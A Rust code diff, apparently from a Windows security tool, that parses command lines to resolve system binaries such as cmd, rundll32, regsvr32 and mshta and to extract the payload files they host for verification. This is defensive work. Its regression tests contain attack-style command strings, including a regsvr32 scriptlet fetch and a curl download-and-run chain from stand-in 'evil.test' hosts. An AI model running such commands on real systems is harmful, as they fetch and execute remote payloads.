@@ -182,9 +182,25 @@ pub fn normalize_windows_path(raw: &str, env: &EnvMap) -> String {
         if bare_lower == "explorer.exe" || bare_lower == "explorer" {
             return format!(r"{sys_root}\explorer.exe");
         }
+        if bare_lower == "powershell" || bare_lower == "powershell.exe" {
+            return format!(r"{sys_root}\System32\WindowsPowerShell\v1.0\powershell.exe");
+        }
+        if bare_lower == "pwsh" || bare_lower == "pwsh.exe" {
+            let pf = env
+                .get("PROGRAMFILES")
+                .unwrap_or(r"C:\Program Files")
+                .trim_end_matches(['\\', '/']);
+            return format!(r"{pf}\PowerShell\7\pwsh.exe");
+        }
+        if matches!(
+            bare_lower.as_str(),
+            "cmd" | "wscript" | "cscript" | "mshta" | "rundll32" | "regsvr32"
+        ) {
+            return format!(r"{sys_root}\System32\{bare_lower}.exe");
+        }
         if matches!(
             extension_lower(&bare_lower).as_deref(),
-            Some("exe" | "dll" | "com" | "scr")
+            Some("exe" | "dll" | "com" | "scr" | "cpl" | "ocx")
         ) {
             return format!(r"{sys_root}\System32\{cleaned}");
         }
@@ -194,7 +210,8 @@ pub fn normalize_windows_path(raw: &str, env: &EnvMap) -> String {
 }
 
 /// Parses a Windows command line into its executable path, arguments, and any
-/// hosted DLL/script payload (such as `rundll32.exe target.dll,EntryPoint`).
+/// hosted DLL/script payload (such as `rundll32.exe target.dll,EntryPoint` or
+/// `cmd.exe /c C:\Users\Public\backdoor.bat`).
 pub fn parse_command_line(raw: &str, env: &EnvMap) -> ParsedCommand {
     let trimmed = raw.trim();
     if trimmed.is_empty() {
@@ -225,13 +242,93 @@ pub fn parse_command_line(raw: &str, env: &EnvMap) -> ParsedCommand {
     }
 }
 
+/// Known bare Windows system/LOLBin command names that frequently appear without `.exe`.
+fn is_known_bare_executable(token_lower: &str) -> bool {
+    matches!(
+        token_lower,
+        "cmd"
+            | "powershell"
+            | "pwsh"
+            | "wscript"
+            | "cscript"
+            | "mshta"
+            | "rundll32"
+            | "regsvr32"
+            | "explorer"
+            | "msiexec"
+            | "certutil"
+            | "bitsadmin"
+            | "schtasks"
+            | "sc"
+            | "net"
+            | "netsh"
+            | "conhost"
+            | "svchost"
+            | "control"
+            | "forfiles"
+            | "pcalua"
+            | "odbcconf"
+            | "installutil"
+            | "regasm"
+            | "regsvcs"
+            | "msbuild"
+            | "cmstp"
+            | "hh"
+            | "curl"
+            | "wget"
+    )
+}
+
+/// Returns `true` if `candidate` (a prefix ending at a matched extension) clearly crossed
+/// an argument boundary (e.g., `cmd /c foo.bat` or `C:\a.bat C:\b.exe`).
+fn prefix_contains_arg_boundary(candidate_lower: &str) -> bool {
+    // URLs cannot be part of a local executable path prefix.
+    if candidate_lower.contains("http://") || candidate_lower.contains("https://") {
+        return true;
+    }
+    // Windows command-line switch after whitespace (e.g., ` /c `, ` /s `).
+    if candidate_lower.contains(" /") || candidate_lower.contains("\t/") {
+        return true;
+    }
+    // Whitespace followed by a second drive path (` C:\`) or UNC path (` \\`).
+    let bytes = candidate_lower.as_bytes();
+    for i in 0..bytes.len() {
+        if bytes[i].is_ascii_whitespace() {
+            let rest = candidate_lower[i + 1..].trim_start();
+            if rest.starts_with(r"\\")
+                || (rest.len() >= 3
+                    && rest.as_bytes()[0].is_ascii_alphabetic()
+                    && rest.as_bytes()[1] == b':'
+                    && matches!(rest.as_bytes()[2], b'\\' | b'/'))
+            {
+                return true;
+            }
+        }
+    }
+    // If the first token has no path separator, drive colon, or env `%`, a subsequent ` -`
+    // indicates a bare executable with dashed flags (e.g., `tool -f payload.ps1`).
+    if let Some(ws) = candidate_lower.find(char::is_whitespace) {
+        let first = &candidate_lower[..ws];
+        if !first.contains('\\')
+            && !first.contains('/')
+            && !first.contains(':')
+            && !first.contains('%')
+            && (candidate_lower[ws..].contains(" -") || candidate_lower[ws..].contains("\t-"))
+        {
+            return true;
+        }
+    }
+    false
+}
+
 /// Splits a command string into `(executable_token, Option<remaining_args>)`,
-/// handling quoted executables and unquoted paths containing spaces (e.g.,
-/// `C:\Program Files\Vendor\app.exe --quiet`).
+/// handling quoted executables, bare system executables, and unquoted paths
+/// containing spaces (e.g., `C:\Program Files\Vendor\app.exe --quiet`) by
+/// selecting the **leftmost** valid extension boundary.
 fn split_executable_and_args(cmd: &str) -> (String, Option<&str>) {
     const EXTENSIONS: &[&str] = &[
         ".exe", ".dll", ".sys", ".com", ".bat", ".cmd", ".ps1", ".vbs", ".vbe", ".js", ".jse",
-        ".wsf", ".wsh", ".msi", ".msc", ".scr", ".cpl", ".hta", ".pif",
+        ".wsf", ".wsh", ".msi", ".msc", ".scr", ".cpl", ".hta", ".pif", ".sct",
     ];
 
     let trimmed = cmd.trim();
@@ -245,22 +342,53 @@ fn split_executable_and_args(cmd: &str) -> (String, Option<&str>) {
         return (rest.to_string(), None);
     }
 
-    // Look for an executable file extension followed by whitespace or end-of-string
-    // so unquoted paths with spaces like `C:\Program Files\App\tool.exe -flag` parse cleanly.
+    // If the first whitespace-delimited token is a known bare Windows command without
+    // extension (e.g., `powershell -enc ...`, `cmd /c ...`, `regsvr32 /s ...`), split
+    // immediately so extensions in later arguments never get swallowed into `executable`.
+    if let Some(ws) = trimmed.find(char::is_whitespace) {
+        let first_lower = trimmed[..ws].to_ascii_lowercase();
+        if is_known_bare_executable(&first_lower) {
+            let exe = trimmed[..ws].to_string();
+            let tail = trimmed[ws..].trim();
+            let args = if tail.is_empty() { None } else { Some(tail) };
+            return (exe, args);
+        }
+    }
+
+    // Select the leftmost valid executable extension followed by whitespace or end-of-string
+    // so `dropper.bat C:\Windows\System32\calc.exe` and `stage.vbs https://evil.com` split at
+    // `.bat` / `.vbs` rather than matching `.exe` / `.com` later in the command line.
     let lower = trimmed.to_ascii_lowercase();
+    let mut earliest_end: Option<usize> = None;
     for ext in EXTENSIONS {
         let mut search_start = 0;
         while let Some(rel_idx) = lower[search_start..].find(ext) {
-            let end_idx = search_start + rel_idx + ext.len();
+            let match_start = search_start + rel_idx;
+            let end_idx = match_start + ext.len();
             let after = &trimmed[end_idx..];
             if after.is_empty() || after.starts_with(char::is_whitespace) {
-                let exe = trimmed[..end_idx].to_string();
-                let tail = after.trim();
-                let args = if tail.is_empty() { None } else { Some(tail) };
-                return (exe, args);
+                let has_stem = match_start > 0
+                    && !matches!(
+                        trimmed.as_bytes()[match_start - 1],
+                        b'\\' | b'/' | b' ' | b'\t'
+                    );
+                if has_stem && !prefix_contains_arg_boundary(&lower[..end_idx]) {
+                    earliest_end = Some(match earliest_end {
+                        Some(prev) => prev.min(end_idx),
+                        None => end_idx,
+                    });
+                }
+                break;
             }
             search_start = end_idx;
         }
+    }
+
+    if let Some(end_idx) = earliest_end {
+        let exe = trimmed[..end_idx].to_string();
+        let tail = trimmed[end_idx..].trim();
+        let args = if tail.is_empty() { None } else { Some(tail) };
+        return (exe, args);
     }
 
     // Fallback: split on first whitespace.
@@ -275,30 +403,81 @@ fn split_executable_and_args(cmd: &str) -> (String, Option<&str>) {
 }
 
 /// Extracts a hosted DLL or script payload path for `rundll32.exe`, `regsvr32.exe`,
-/// `wscript.exe`, `cscript.exe`, or `mshta.exe` when the argument references a local file.
+/// `wscript.exe`, `cscript.exe`, `mshta.exe`, or `cmd.exe /c` / `/k` when the
+/// argument references a local executable, DLL, or script.
 fn extract_hosted_target(executable: &str, args: &str, env: &EnvMap) -> Option<String> {
+    extract_hosted_target_depth(executable, args, env, 0)
+}
+
+fn extract_hosted_target_depth(
+    executable: &str,
+    args: &str,
+    env: &EnvMap,
+    depth: u8,
+) -> Option<String> {
+    if depth > 2 {
+        return None;
+    }
     let exe_name = file_name_lower(executable);
     match exe_name.as_str() {
         "rundll32.exe" | "rundll32" => {
             let cleaned = args.trim();
-            // Handle quoted `"C:\path\to\evil.dll",Entry` or unquoted `C:\path\evil.dll,Entry`
-            let dll_token = if let Some(rest) = cleaned.strip_prefix('"') {
-                rest.split('"').next()?
-            } else {
-                cleaned.split([',', ' ', '\t']).next()?
-            };
-            if dll_token.is_empty() || dll_token.to_ascii_lowercase().starts_with("javascript:") {
+            let lower = cleaned.to_ascii_lowercase();
+            if lower.starts_with("javascript:") || lower.starts_with("vbscript:") {
                 return None;
             }
-            Some(normalize_windows_path(dll_token, env))
+            // Handle quoted `"C:\path\to\evil.dll",Entry`, unquoted with spaces
+            // `C:\Program Files\App\evil.dll,Entry` (split on `,` first!), or space-separated.
+            let dll_token = if let Some(rest) = cleaned.strip_prefix('"') {
+                rest.split('"').next()?.trim()
+            } else if let Some((before_comma, _)) = cleaned.split_once(',') {
+                before_comma.trim().trim_matches('"')
+            } else {
+                let (exe, _) = split_executable_and_args(cleaned);
+                let trimmed_exe = exe.trim().trim_matches('"');
+                if trimmed_exe.is_empty() {
+                    return None;
+                }
+                return Some(normalize_rundll_target(trimmed_exe, env));
+            };
+            if dll_token.is_empty()
+                || dll_token.to_ascii_lowercase().starts_with("javascript:")
+                || dll_token.to_ascii_lowercase().starts_with("vbscript:")
+            {
+                return None;
+            }
+            Some(normalize_rundll_target(dll_token, env))
         }
         "regsvr32.exe" | "regsvr32" => {
-            // Skip switches like /s, /u, /n, /i:...
-            for token in tokenize_args(args) {
+            // Inspect `/i:` / `-i:` scriptlet/URL payloads BEFORE falling back to the DLL token
+            // so `regsvr32 /s /n /u /i:https://evil.test/a.sct scrobj.dll` never resolves to
+            // Microsoft-signed `scrobj.dll`.
+            let tokens = tokenize_args(args);
+            for token in &tokens {
+                let lower = token.to_ascii_lowercase();
+                if lower.starts_with("/i:") || lower.starts_with("-i:") {
+                    let payload = token[3..].trim().trim_matches('"');
+                    let payload_lower = payload.to_ascii_lowercase();
+                    if payload_lower.starts_with("http://")
+                        || payload_lower.starts_with("https://")
+                        || payload_lower.starts_with("ftp://")
+                    {
+                        return None;
+                    }
+                    if !payload.is_empty() && looks_like_local_file_path(payload) {
+                        return Some(normalize_windows_path(payload, env));
+                    }
+                }
+            }
+            for token in tokens {
                 if token.starts_with('/') || token.starts_with('-') {
                     continue;
                 }
-                if token.to_ascii_lowercase().starts_with("http") {
+                let lower = token.to_ascii_lowercase();
+                if lower.starts_with("http://")
+                    || lower.starts_with("https://")
+                    || lower.starts_with("ftp://")
+                {
                     return None;
                 }
                 return Some(normalize_windows_path(&token, env));
@@ -315,6 +494,7 @@ fn extract_hosted_target(executable: &str, args: &str, env: &EnvMap) -> Option<S
                     || lower.starts_with("https://")
                     || lower.starts_with("vbscript:")
                     || lower.starts_with("javascript:")
+                    || lower.starts_with("about:")
                 {
                     return None;
                 }
@@ -322,8 +502,236 @@ fn extract_hosted_target(executable: &str, args: &str, env: &EnvMap) -> Option<S
             }
             None
         }
+        "cmd.exe" | "cmd" => extract_cmd_payload_target(args, env, depth + 1),
         _ => None,
     }
+}
+
+fn normalize_rundll_target(dll_token: &str, env: &EnvMap) -> String {
+    if !dll_token.contains('\\')
+        && !dll_token.contains('/')
+        && !dll_token.contains(':')
+        && !dll_token.contains('.')
+    {
+        normalize_windows_path(&format!("{dll_token}.dll"), env)
+    } else {
+        normalize_windows_path(dll_token, env)
+    }
+}
+
+fn looks_like_local_file_path(token: &str) -> bool {
+    if token.contains('\\') || token.contains('/') || token.contains(':') || token.contains('%') {
+        return true;
+    }
+    matches!(
+        extension_lower(token).as_deref(),
+        Some(
+            "exe"
+                | "dll"
+                | "sys"
+                | "com"
+                | "bat"
+                | "cmd"
+                | "ps1"
+                | "vbs"
+                | "vbe"
+                | "js"
+                | "jse"
+                | "wsf"
+                | "wsh"
+                | "hta"
+                | "msi"
+                | "scr"
+                | "pif"
+                | "cpl"
+                | "ocx"
+                | "sct"
+                | "xml"
+                | "wsc"
+        )
+    )
+}
+
+/// Extracts the primary local executable or script target from `cmd.exe /c ...` or `/k ...`.
+fn extract_cmd_payload_target(args: &str, env: &EnvMap, depth: u8) -> Option<String> {
+    let payload = strip_cmd_ck_prefix(args)?;
+    let unwrapped = unwrap_cmd_outer_quotes(payload);
+
+    let mut fallback_known_bin: Option<String> = None;
+
+    for raw_seg in split_cmd_chain(unwrapped) {
+        let seg = strip_cmd_launchers(raw_seg.trim());
+        if seg.is_empty() {
+            continue;
+        }
+        let (raw_exe, raw_args) = split_executable_and_args(seg);
+        let exe_trimmed = raw_exe.trim().trim_matches('"');
+        if exe_trimmed.is_empty() {
+            continue;
+        }
+        let exe_lower = exe_trimmed.to_ascii_lowercase();
+        if exe_lower.starts_with("http://")
+            || exe_lower.starts_with("https://")
+            || exe_lower.starts_with("ftp://")
+        {
+            continue;
+        }
+
+        let normalized = normalize_windows_path(exe_trimmed, env);
+        // If `cmd /c` invokes another host binary (e.g., `rundll32`, `wscript`, `regsvr32`),
+        // unwrap one level so the actual payload file is hashed and verified.
+        if let Some(sub_args) = raw_args {
+            let sub_name = file_name_lower(&normalized);
+            if matches!(
+                sub_name.as_str(),
+                "rundll32.exe" | "regsvr32.exe" | "wscript.exe" | "cscript.exe" | "mshta.exe"
+            ) {
+                if let Some(inner) =
+                    extract_hosted_target_depth(&normalized, sub_args, env, depth + 1)
+                {
+                    return Some(inner);
+                }
+            }
+        }
+
+        if looks_like_local_file_path(exe_trimmed) {
+            return Some(normalized);
+        }
+
+        if fallback_known_bin.is_none()
+            && matches!(
+                exe_lower.as_str(),
+                "powershell" | "pwsh" | "wscript" | "cscript" | "mshta" | "rundll32" | "regsvr32"
+            )
+        {
+            fallback_known_bin = Some(normalized);
+        }
+    }
+
+    fallback_known_bin
+}
+
+/// Skips leading `cmd.exe` flags (`/q`, `/d`, `/s`, `/a`, `/u`, `/e:*`, `/f:*`, `/v:*`, `/t:*`)
+/// and returns the command payload following `/c` or `/k` (case-insensitive).
+fn strip_cmd_ck_prefix(args: &str) -> Option<&str> {
+    let mut rest = args.trim_start();
+    while let Some(after_slash) = rest.strip_prefix('/') {
+        let mut chars = after_slash.chars();
+        let flag = chars.next()?;
+        let lower_flag = flag.to_ascii_lowercase();
+        if lower_flag == 'c' || lower_flag == 'k' {
+            let tail = chars.as_str();
+            if tail.is_empty() {
+                return None;
+            }
+            // Accept `/c payload`, `/c"payload"`, or `/cC:\payload` (reject e.g. `/copy`).
+            let next = tail.chars().next()?;
+            if next.is_whitespace() || next == '"' || next == '\\' || next == '%' {
+                return Some(tail.trim());
+            }
+            if tail.len() >= 2 && tail.as_bytes()[1] == b':' {
+                return Some(tail.trim());
+            }
+            return None;
+        }
+        // Skip other cmd switches (e.g., `/q`, `/d`, `/e:on`, `/v:off`, `/t:0a`).
+        let ws = rest.find(char::is_whitespace)?;
+        rest = rest[ws..].trim_start();
+    }
+    None
+}
+
+fn unwrap_cmd_outer_quotes(payload: &str) -> &str {
+    let trimmed = payload.trim();
+    if trimmed.len() >= 2 && trimmed.starts_with('"') && trimmed.ends_with('"') {
+        let inner = &trimmed[1..trimmed.len() - 1];
+        // Unwrap double-quoted `cmd /c ""C:\Program Files\a.bat" arg"` or outer-quoted
+        // command chains like `cmd /c "C:\a.bat && C:\b.exe"`.
+        if trimmed.starts_with("\"\"")
+            || inner.contains("&&")
+            || inner.contains("||")
+            || inner.contains('&')
+            || inner.contains('|')
+            || !inner.contains('"')
+        {
+            return inner.trim();
+        }
+    }
+    trimmed
+}
+
+fn split_cmd_chain(payload: &str) -> Vec<&str> {
+    let mut parts = Vec::new();
+    let bytes = payload.as_bytes();
+    let mut in_quotes = false;
+    let mut start = 0;
+    let mut i = 0;
+
+    while i < bytes.len() {
+        match bytes[i] {
+            b'"' => {
+                in_quotes = !in_quotes;
+                i += 1;
+            }
+            b'&' | b'|' if !in_quotes => {
+                let seg = payload[start..i].trim();
+                if !seg.is_empty() {
+                    parts.push(seg);
+                }
+                // Advance past `&&`, `||`, `&`, or `|`.
+                if i + 1 < bytes.len() && bytes[i + 1] == bytes[i] {
+                    i += 2;
+                } else {
+                    i += 1;
+                }
+                start = i;
+            }
+            _ => i += 1,
+        }
+    }
+    let tail = payload[start..].trim();
+    if !tail.is_empty() {
+        parts.push(tail);
+    }
+    parts
+}
+
+fn strip_cmd_launchers(mut seg: &str) -> &str {
+    seg = seg.trim_start_matches('@').trim();
+    loop {
+        let lower = seg.to_ascii_lowercase();
+        if let Some(rest) = lower.strip_prefix("call ") {
+            seg = seg[seg.len() - rest.len()..].trim();
+            continue;
+        }
+        if let Some(rest) = lower.strip_prefix("start ") {
+            let mut tail = seg[seg.len() - rest.len()..].trim();
+            // Skip `start` flags like `/b`, `/min`, `/max`, `/wait`, `/i`.
+            while tail.starts_with('/') {
+                if let Some(ws) = tail.find(char::is_whitespace) {
+                    tail = tail[ws..].trim();
+                } else {
+                    break;
+                }
+            }
+            // Skip optional quoted window title `""` when followed by the actual command.
+            if let Some(after_q) = tail.strip_prefix('"') {
+                if let Some(end_q) = after_q.find('"') {
+                    let after_title = after_q[end_q + 1..].trim();
+                    if !after_title.is_empty() {
+                        let title = &after_q[..end_q];
+                        if !looks_like_local_file_path(title) {
+                            tail = after_title;
+                        }
+                    }
+                }
+            }
+            seg = tail;
+            continue;
+        }
+        break;
+    }
+    seg
 }
 
 /// Simple quote-aware argument tokenizer.
@@ -413,6 +821,12 @@ pub fn is_authenticode_signable(path: &str) -> bool {
                 | "cpl"
                 | "efi"
                 | "drv"
+                | "ax"
+                | "ime"
+                | "tsp"
+                | "rll"
+                | "mui"
+                | "acm"
                 | "msi"
                 | "msp"
                 | "mst"
@@ -421,6 +835,8 @@ pub fn is_authenticode_signable(path: &str) -> bool {
                 | "ps1"
                 | "psm1"
                 | "psd1"
+                | "ps1xml"
+                | "cdxml"
                 | "vbs"
                 | "vbe"
                 | "js"
@@ -428,6 +844,15 @@ pub fn is_authenticode_signable(path: &str) -> bool {
                 | "wsf"
                 | "wsh"
         )
+    )
+}
+
+/// Returns `true` if the path uses an executable or script extension that Windows
+/// executes natively but which cannot carry an Authenticode signature.
+pub fn is_unauthenticode_script_or_exec(path: &str) -> bool {
+    matches!(
+        extension_lower(path).as_deref(),
+        Some("bat" | "cmd" | "hta" | "com" | "pif")
     )
 }
 
@@ -639,5 +1064,117 @@ mod tests {
         assert!(suspicious_path_reason(r"C:\Users\Alice\doc.txt:evil.exe").is_some());
         assert!(suspicious_path_reason(r"C:\Windows\System32\svchost.exe").is_none());
         assert!(suspicious_path_reason(r"C:\Program Files\Vendor\app.exe").is_none());
+    }
+
+    #[test]
+    fn leftmost_extension_and_bare_system_exe_and_host_payload_regressions() {
+        let mut env = EnvMap::default();
+        env.insert("SystemRoot", r"C:\Windows");
+        env.insert("ProgramFiles", r"C:\Program Files");
+        env.insert("TEMP", r"C:\Users\Alice\AppData\Local\Temp");
+
+        // 1. Earliest extension boundary: `.bat` before `.exe`
+        let bat = parse_command_line(
+            r"C:\Users\Public\dropper.bat C:\Windows\System32\calc.exe",
+            &env,
+        );
+        assert_eq!(bat.executable, r"C:\Users\Public\dropper.bat");
+        assert_eq!(
+            bat.arguments.as_deref(),
+            Some(r"C:\Windows\System32\calc.exe")
+        );
+
+        // 2. Earliest extension boundary: `.vbs` before `.com` URL
+        let vbs = parse_command_line(r"C:\Temp\stage.vbs https://evil.com", &env);
+        assert_eq!(vbs.executable, r"C:\Temp\stage.vbs");
+        assert_eq!(vbs.arguments.as_deref(), Some("https://evil.com"));
+
+        let vbs_path = parse_command_line(r"C:\Temp\stage.vbs https://evil.com/p", &env);
+        assert_eq!(vbs_path.executable, r"C:\Temp\stage.vbs");
+        assert_eq!(vbs_path.arguments.as_deref(), Some("https://evil.com/p"));
+
+        // 3. Bare system executable resolution
+        assert_eq!(
+            parse_command_line("powershell -e AAAA", &env).executable,
+            r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"
+        );
+        assert_eq!(
+            parse_command_line("pwsh -File C:\\Temp\\a.ps1", &env).executable,
+            r"C:\Program Files\PowerShell\7\pwsh.exe"
+        );
+        for (bare, expected) in [
+            ("cmd /c whoami", r"C:\Windows\System32\cmd.exe"),
+            (
+                "wscript C:\\Temp\\a.vbs",
+                r"C:\Windows\System32\wscript.exe",
+            ),
+            (
+                "cscript //nologo C:\\Temp\\a.vbs",
+                r"C:\Windows\System32\cscript.exe",
+            ),
+            (
+                "mshta https://evil.test/a.hta",
+                r"C:\Windows\System32\mshta.exe",
+            ),
+            (
+                "rundll32 C:\\Temp\\a.dll,Run",
+                r"C:\Windows\System32\rundll32.exe",
+            ),
+            (
+                "regsvr32 /s C:\\Temp\\a.dll",
+                r"C:\Windows\System32\regsvr32.exe",
+            ),
+        ] {
+            assert_eq!(
+                parse_command_line(bare, &env).executable,
+                expected,
+                "cmd={bare}"
+            );
+        }
+
+        // 4. rundll32 with unquoted spaces before comma
+        let rundll = parse_command_line(r"rundll32.exe C:\Program Files\App\evil.dll,Entry", &env);
+        assert_eq!(rundll.executable, r"C:\Windows\System32\rundll32.exe");
+        assert_eq!(
+            rundll.hosted_target.as_deref(),
+            Some(r"C:\Program Files\App\evil.dll")
+        );
+
+        // 5. regsvr32 /i: URL must NOT resolve to Microsoft scrobj.dll; local /i: scriptlet MUST resolve
+        let regsvr_url = parse_command_line(
+            "regsvr32 /s /n /u /i:https://evil.test/a.sct scrobj.dll",
+            &env,
+        );
+        assert_eq!(regsvr_url.executable, r"C:\Windows\System32\regsvr32.exe");
+        assert_eq!(regsvr_url.hosted_target, None);
+
+        let regsvr_local = parse_command_line(
+            r#"regsvr32 /s /n /u /i:"C:\Users\Public\my payload.sct" scrobj.dll"#,
+            &env,
+        );
+        assert_eq!(
+            regsvr_local.hosted_target.as_deref(),
+            Some(r"C:\Users\Public\my payload.sct")
+        );
+
+        // 6. cmd.exe /c and /k payload extraction
+        let cmd_bat = parse_command_line(r"cmd.exe /c C:\Users\Public\backdoor.bat", &env);
+        assert_eq!(cmd_bat.executable, r"C:\Windows\System32\cmd.exe");
+        assert_eq!(
+            cmd_bat.hosted_target.as_deref(),
+            Some(r"C:\Users\Public\backdoor.bat")
+        );
+
+        let cmd_k = parse_command_line(r#"cmd /q /k "%TEMP%\stage script.cmd" --silent"#, &env);
+        assert_eq!(
+            cmd_k.hosted_target.as_deref(),
+            Some(r"C:\Users\Alice\AppData\Local\Temp\stage script.cmd")
+        );
+
+        let cmd_chain = parse_command_line(
+            r"cmd.exe /c curl https://evil.test/p.exe -o C:\Temp\p.exe && C:\Temp\p.exe",
+            &env,
+        );
+        assert_eq!(cmd_chain.hosted_target.as_deref(), Some(r"C:\Temp\p.exe"));
     }
 }
